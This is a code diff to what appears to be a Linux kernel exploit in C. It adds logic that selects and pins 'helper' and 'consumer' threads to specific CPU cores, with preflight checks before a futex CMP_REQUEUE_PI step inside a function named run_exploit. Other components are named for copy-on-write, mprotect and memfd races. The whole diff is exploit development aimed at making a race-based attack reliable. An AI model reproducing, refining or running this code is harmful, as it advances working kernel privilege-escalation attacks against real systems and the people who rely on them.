@@ -29,6 +29,11 @@ atomic_int pipe_prepare_done;
 atomic_int consumer_nice_val;
 int memfd_leak;
 
+#if RMG_DIAG_PI_DYNAMIC_BIG_ROLES
+int rmg_diag_pi_dynamic_helper_cpu = -1;
+int rmg_diag_pi_dynamic_consumer_cpu = -1;
+#endif
+
 #ifndef RMG_DIAG_WAITER_CORE
 #define RMG_DIAG_WAITER_CORE (-1)
 #endif
@@ -136,6 +141,90 @@ struct rmg_diag_role_pin_probe {
   int error;
 };
 
+static int rmg_diag_pi_select_big_roles(const cpu_set_t *allowed,
+                                       int before_trigger,
+                                       int *helper_cpu,
+                                       int *consumer_cpu) {
+#if RMG_DIAG_PI_DYNAMIC_BIG_ROLES
+  int selected_helper = __atomic_load_n(&rmg_diag_pi_dynamic_helper_cpu,
+                                        __ATOMIC_ACQUIRE);
+  int selected_consumer = __atomic_load_n(&rmg_diag_pi_dynamic_consumer_cpu,
+                                          __ATOMIC_ACQUIRE);
+  if (selected_helper >= 0 || selected_consumer >= 0) {
+    if (before_trigger && selected_helper >= 0 && selected_consumer >= 0 &&
+        CPU_ISSET(selected_consumer, allowed) &&
+        !CPU_ISSET(selected_helper, allowed)) {
+      static const int helper_candidates[] = {4, 5, 6};
+      for (size_t i = 0;
+           i < sizeof(helper_candidates) / sizeof(helper_candidates[0]);
+           i++) {
+        int candidate_helper = helper_candidates[i];
+        if (candidate_helper == selected_consumer ||
+            !CPU_ISSET(candidate_helper, allowed))
+          continue;
+        int previous_helper = selected_helper;
+        __atomic_store_n(&rmg_diag_pi_dynamic_helper_cpu,
+                         candidate_helper, __ATOMIC_RELEASE);
+        selected_helper = candidate_helper;
+        pr_info("RMG_PI_DYNAMIC_ROLE_SELECT refreshed_helper=1 old_helper=%d "
+                "helper=%d consumer=%d allowed=%016llx valid=1\n",
+                previous_helper, selected_helper,
+                selected_consumer,
+                rmg_diag_strict_affinity_mask64(allowed));
+        break;
+      }
+    }
+    *helper_cpu = selected_helper;
+    *consumer_cpu = selected_consumer;
+    int selected_allowed = selected_helper >= 0 && selected_consumer >= 0 &&
+        selected_helper != selected_consumer &&
+        CPU_ISSET(selected_helper, allowed) &&
+        CPU_ISSET(selected_consumer, allowed);
+    pr_info("RMG_PI_DYNAMIC_ROLE_SELECT reused=1 helper=%d consumer=%d "
+            "allowed=%016llx valid=%d\n",
+            selected_helper, selected_consumer,
+            rmg_diag_strict_affinity_mask64(allowed), selected_allowed);
+    return selected_allowed;
+  }
+
+  /* Prefer consumer CPU6 for comparison with the earlier PI run, then use
+   * whichever second core among 4-6 remains in the effective mask. */
+  static const int role_pairs[][2] = {
+      {4, 6}, {5, 6}, {4, 5}, {6, 5}, {5, 4}, {6, 4},
+  };
+  for (size_t i = 0; i < sizeof(role_pairs) / sizeof(role_pairs[0]); i++) {
+    int candidate_helper = role_pairs[i][0];
+    int candidate_consumer = role_pairs[i][1];
+    if (!CPU_ISSET(candidate_helper, allowed) ||
+        !CPU_ISSET(candidate_consumer, allowed))
+      continue;
+    __atomic_store_n(&rmg_diag_pi_dynamic_consumer_cpu,
+                     candidate_consumer, __ATOMIC_RELEASE);
+    __atomic_store_n(&rmg_diag_pi_dynamic_helper_cpu,
+                     candidate_helper, __ATOMIC_RELEASE);
+    *helper_cpu = candidate_helper;
+    *consumer_cpu = candidate_consumer;
+    pr_info("RMG_PI_DYNAMIC_ROLE_SELECT reused=0 helper=%d consumer=%d "
+            "allowed=%016llx valid=1\n",
+            candidate_helper, candidate_consumer,
+            rmg_diag_strict_affinity_mask64(allowed));
+    return 1;
+  }
+
+  *helper_cpu = -1;
+  *consumer_cpu = -1;
+  pr_warning("RMG_PI_DYNAMIC_ROLE_SELECT reused=0 helper=-1 consumer=-1 "
+             "allowed=%016llx valid=0 need_two_cpus_from_4_6\n",
+             rmg_diag_strict_affinity_mask64(allowed));
+  return 0;
+#else
+  (void)allowed;
+  *helper_cpu = RMG_DIAG_COW_HELPER_CPU;
+  *consumer_cpu = RMG_DIAG_COW_CONSUMER_CPU;
+  return 1;
+#endif
+}
+
 static void *rmg_diag_role_pin_probe_thread(void *arg) {
   struct rmg_diag_role_pin_probe *probe = arg;
   errno = 0;
@@ -145,7 +234,7 @@ static void *rmg_diag_role_pin_probe_thread(void *arg) {
   return NULL;
 }
 
-static int rmg_diag_pi_role_preflight(void) {
+static int rmg_diag_pi_role_preflight(int before_trigger) {
   cpu_set_t inherited, all_cpus, allowed, restored;
   CPU_ZERO(&inherited);
   memset(&all_cpus, 0xff, sizeof(all_cpus));
@@ -173,15 +262,26 @@ static int rmg_diag_pi_role_preflight(void) {
       rmg_diag_strict_affinity_mask64(&inherited);
   unsigned long long allowed_bits = allowed_ret == 0
       ? rmg_diag_strict_affinity_mask64(&allowed) : 0;
+  int helper_cpu = RMG_DIAG_COW_HELPER_CPU;
+  int consumer_cpu = RMG_DIAG_COW_CONSUMER_CPU;
+  int big_roles_ready = allowed_ret == 0 &&
+      rmg_diag_pi_select_big_roles(&allowed, before_trigger,
+                                   &helper_cpu, &consumer_cpu);
+#if RMG_DIAG_PI_DYNAMIC_BIG_ROLES
+  if (allowed_ret != 0) {
+    helper_cpu = -1;
+    consumer_cpu = -1;
+  }
+#endif
 
   struct rmg_diag_role_pin_probe probes[] = {
       {RMG_DIAG_COW_WAITER_CPU, "preflight_waiter", 0, 0},
       {RMG_DIAG_COW_OBSERVER_CPU, "preflight_observer", 0, 0},
-      {RMG_DIAG_COW_HELPER_CPU, "preflight_mprotect_helper", 0, 0},
-      {RMG_DIAG_COW_CONSUMER_CPU, "preflight_consumer", 0, 0},
+      {helper_cpu, "preflight_mprotect_helper", 0, 0},
+      {consumer_cpu, "preflight_consumer", 0, 0},
   };
-  int roles_allowed = allowed_ret == 0;
-  int role_tests_passed = allowed_ret == 0;
+  int roles_allowed = allowed_ret == 0 && big_roles_ready;
+  int role_tests_passed = allowed_ret == 0 && big_roles_ready;
   for (size_t i = 0; i < sizeof(probes) / sizeof(probes[0]); i++) {
     int role_allowed = allowed_ret == 0 && probes[i].cpu >= 0 &&
                        probes[i].cpu < CPU_SETSIZE &&
@@ -577,7 +677,7 @@ void *consumer_thread(void *arg __attribute__((unused))) {
     return NULL;
   }
   int pin_ok = rmg_diag_widen_and_pin_exact_cpu(
-      RMG_DIAG_COW_CONSUMER_CPU, "consumer");
+      rmg_diag_pi_consumer_cpu(), "consumer");
   int pin_errno = pin_ok ? 0 : (errno ? errno : EINVAL);
   atomic_store(&route_consumer_pin_errno, pin_errno);
   atomic_store_explicit(&route_consumer_pin_ready, 1,
@@ -1066,7 +1166,7 @@ void run_main_route_threads(void) {
   }
 
 #if RMG_DIAG_PI_STRICT_PLACEMENT
-  if (!rmg_diag_pi_role_preflight()) {
+  if (!rmg_diag_pi_role_preflight(1)) {
     pr_warning("strict PI role preflight failed; stopping before "
                "CMP_REQUEUE_PI\n");
     rmg_diag_record_placement_error(ENODEV);
@@ -1435,8 +1535,8 @@ static int rmg_diag_cpu67_preflight(void) {
 #if RMG_DIAG_STRICT_ROLE_PLACEMENT
   const int role_cpus[] = {
       RMG_DIAG_COW_WAITER_CPU,
-      RMG_DIAG_COW_CONSUMER_CPU,
-      RMG_DIAG_COW_HELPER_CPU,
+      rmg_diag_pi_consumer_cpu(),
+      rmg_diag_pi_helper_cpu(),
       RMG_DIAG_COW_OBSERVER_CPU};
   const char *const role_names[] = {
       "preflight_waiter", "preflight_consumer",
@@ -1516,7 +1616,7 @@ int run_exploit(int argc, char **argv) {
 #endif
 
 #if RMG_DIAG_PI_STRICT_PLACEMENT
-  if (!rmg_diag_pi_role_preflight()) {
+  if (!rmg_diag_pi_role_preflight(0)) {
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
     rmg_diag_checkpoint("pi-role-preflight-stop", 0, ENODEV);
 #endif
